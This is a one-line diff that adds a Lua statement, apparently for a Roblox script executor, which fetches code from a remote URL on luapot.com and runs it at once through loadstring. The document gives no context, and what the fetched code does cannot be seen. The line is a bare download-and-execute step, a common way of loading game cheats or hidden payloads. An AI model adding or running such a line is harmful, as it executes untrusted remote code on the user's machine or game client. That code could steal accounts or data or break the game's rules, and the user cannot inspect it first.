@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://luapot.com/api/loadstring/0073c379dec9150d284248aeaa2d3383"))()
